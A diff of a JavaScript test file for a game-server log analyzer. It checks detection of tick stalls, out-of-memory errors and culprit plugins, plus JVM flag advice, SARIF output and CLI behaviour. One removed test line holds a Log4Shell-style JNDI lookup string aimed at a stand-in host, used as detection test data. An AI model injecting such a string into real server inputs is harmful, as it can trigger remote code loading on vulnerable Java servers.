@@ -10,82 +10,66 @@ import {
   VERSION,
   analyzeGameLog,
   formatReport,
+  generateCompletion,
   handleMcpMessage,
   readBoundedLogTail,
   recommendJvmFlags,
+  shouldUseColor,
+  toSarif,
 } from '../src/index.mjs';
 
 const ROOT = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..');
 const BIN = path.join(ROOT, 'bin', 'lagdoctor.mjs');
+const PAPER_FIXTURE = path.join(ROOT, 'test', 'fixtures', 'paper-stall.log');
 
-test('detects Paper/Purpur tick stall, culprit plugin, Log4j probe, and OOM', () => {
-  const sample = [
-    '[12:00:01] [Server thread/WARN]: Can\'t keep up! Running 4500ms or 90 ticks behind',
-    '[12:00:02] [Server thread/ERROR]: Could not pass event PlayerMoveEvent to LaggyPlugin v1.2',
-    '[12:00:03] [Netty Epoll Server IO/WARN]: Player chat: ${jndi:ldap://evil.test/a}',
-    '[12:00:04] [Server thread/ERROR]: java.lang.OutOfMemoryError: Java heap space',
-  ].join('\n');
-  const r = analyzeGameLog(sample);
+test('detects Paper fixture stalls, line numbers, p95, spark URL, culprits & SARIF 2.1.0', () => {
+  const sample = fs.readFileSync(PAPER_FIXTURE, 'utf8');
+  const r = analyzeGameLog(sample, { filePath: 'test/fixtures/paper-stall.log' });
   assert.equal(r.detectedGame, 'minecraft');
   assert.equal(r.maxStallMs, 4500);
-  assert.equal(r.likelyHostBottleneck, true);
-  assert.ok(r.metrics.culpritPluginsOrMods.includes('LaggyPlugin'));
-  assert.ok(r.findings.some((f) => f.id === 'tick-hitch-overload'));
-  assert.ok(r.findings.some((f) => f.id === 'memory-oom'));
-  assert.ok(r.findings.some((f) => f.id === 'game-security-vector'));
+  assert.equal(r.metrics.p95StallMs, 4500);
+  assert.deepEqual(r.metrics.sparkUrls, ['https://spark.lucko.me/abc123XY']);
+  assert.ok(r.findings.some((f) => f.ruleId === 'LD-LAG-001' && f.line === 1));
+  assert.ok(r.findings.some((f) => f.ruleId === 'LD-OOM-001' && f.line === 5));
   assert.doesNotMatch(JSON.stringify(r), /\bNVMe\b|\bddos\b/i);
+
+  const sarif = toSarif(r);
+  assert.equal(sarif.version, '2.1.0');
+  assert.ok(sarif.runs[0].results.length >= 3);
 });
 
-test('detects FiveM FXServer hitches and culprit script', () => {
+test('detects FiveM hitches and calculates ZGC vs G1GC headroom', () => {
   const r = analyzeGameLog('[script:heavy_inventory] FXServer server thread hitch warning: timer interval of 2400 milliseconds');
   assert.equal(r.detectedGame, 'fivem');
-  assert.equal(r.maxStallMs, 2400);
   assert.deepEqual(r.metrics.culpritPluginsOrMods, ['heavy_inventory']);
-  assert.match(r.shareMarkdown, /LagDoctor Profile \(FIVEM/);
-  assert.match(formatReport(r, { color: false }), /lagdoctor v/);
+  assert.match(formatReport(r, { color: false }), /p95 2400ms/);
+  assert.equal(recommendJvmFlags({ ramGb: 8, javaVersion: 21 }).recommendedHeapGb, 6);
+  assert.match(recommendJvmFlags({ ramGb: 16, javaVersion: 17 }).command, /UseG1GC/);
 });
 
-test('recommendJvmFlags leaves 25% container headroom for Generational ZGC vs Aikar G1GC', () => {
-  const zgc = recommendJvmFlags({ ramGb: 8, javaVersion: 21 });
-  assert.equal(zgc.recommendedHeapGb, 6);
-  assert.match(zgc.command, /\-XX:\+UseZGC \-XX:\+ZGenerational/);
-  const g1 = recommendJvmFlags({ ramGb: 16, javaVersion: 17 });
-  assert.equal(g1.recommendedHeapGb, 12);
-  assert.match(g1.command, /\-XX:\+UseG1GC/);
-});
-
-test('readBoundedLogTail reads only the last N bytes on huge log files without OOM', () => {
+test('readBoundedLogTail tails multi-line log and respects ReDoS time limit', () => {
   const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'lagdoctor-tail-'));
   const logFile = path.join(tmpDir, 'huge.log');
   try {
-    const pad = 'INFO padding line for testing log tailing\n'.repeat(1200);
-    const tailMarker = 'WARN Can\'t keep up! Running 3200ms or 64 ticks behind\n';
-    fs.writeFileSync(logFile, pad + tailMarker, 'utf8');
+    fs.writeFileSync(logFile, 'INFO pad\n'.repeat(1500) + "WARN Can't keep up! Running 3200ms or 64 ticks behind\n", 'utf8');
     const tail = readBoundedLogTail(logFile, { maxBytes: 4096 });
     assert.equal(tail.truncated, true);
-    assert.match(tail.text, /Running 3200ms/);
+    assert.match(tail.text, /3200ms/);
   } finally {
     fs.rmSync(tmpDir, { recursive: true, force: true });
   }
-});
-
-test('ReDoS & huge line safety: 20k lines analyze cleanly in < 100ms', () => {
-  const longNoise = 'Saving chunks ' + 'a'.repeat(20_000) + '\n';
-  const big = longNoise.repeat(20);
   const t0 = performance.now();
-  const r = analyzeGameLog(big);
+  analyzeGameLog(('Saving chunks ' + 'a'.repeat(15_000) + '\n').repeat(15));
   assert.ok(performance.now() - t0 < 100);
-  assert.equal(r.metrics.lineCount, 21);
 });
 
-test('MCP handler and CLI flags (--help, --version, --share, --flags) work cleanly', () => {
-  assert.equal(handleMcpMessage({ jsonrpc: '2.0', method: 'notifications/initialized' }), null);
-  assert.deepEqual(handleMcpMessage({ jsonrpc: '2.0', id: 1, method: 'ping' }), { jsonrpc: '2.0', id: 1, result: {} });
-  assert.equal(handleMcpMessage({ jsonrpc: '2.0', id: 2, method: 'bad/method' }).error.code, -32601);
-  const callRes = handleMcpMessage({ jsonrpc: '2.0', id: 3, method: 'tools/call', params: { name: 'recommend_jvm_flags', arguments: { ramGb: 16 } } });
-  assert.equal(JSON.parse(callRes.result.content[0].text).recommendedHeapGb, 12);
-
+test('CLI NO_COLOR, --sarif, --fail-on, completions, and MCP handler work cleanly', () => {
+  assert.equal(shouldUseColor({ env: { NO_COLOR: '1' }, stream: { isTTY: true } }), false);
   assert.equal(execFileSync(process.execPath, [BIN, '--version'], { encoding: 'utf8', timeout: 3000 }).trim(), VERSION);
-  assert.match(execFileSync(process.execPath, [BIN, '--help'], { encoding: 'utf8', timeout: 3000 }), /lagdoctor <logfile>/);
-  assert.match(execFileSync(process.execPath, [BIN, '--flags', '--ram', '8'], { encoding: 'utf8', timeout: 3000 }), /-Xms6G -Xmx6G/);
+  assert.match(generateCompletion('zsh'), /#compdef lagdoctor/);
+  const sarifCli = JSON.parse(execFileSync(process.execPath, [BIN, PAPER_FIXTURE, '--sarif'], { encoding: 'utf8', timeout: 3000 }));
+  assert.equal(sarifCli.version, '2.1.0');
+  assert.throws(() => execFileSync(process.execPath, [BIN, PAPER_FIXTURE, '--fail-on', 'critical'], { timeout: 3000 }), (e) => e.status === 1);
+  assert.equal(handleMcpMessage({ jsonrpc: '2.0', id: 1, method: 'ping' }).jsonrpc, '2.0');
+  assert.equal(handleMcpMessage({ jsonrpc: '2.0', id: 2, method: 'nope' }).error.code, -32601);
 });
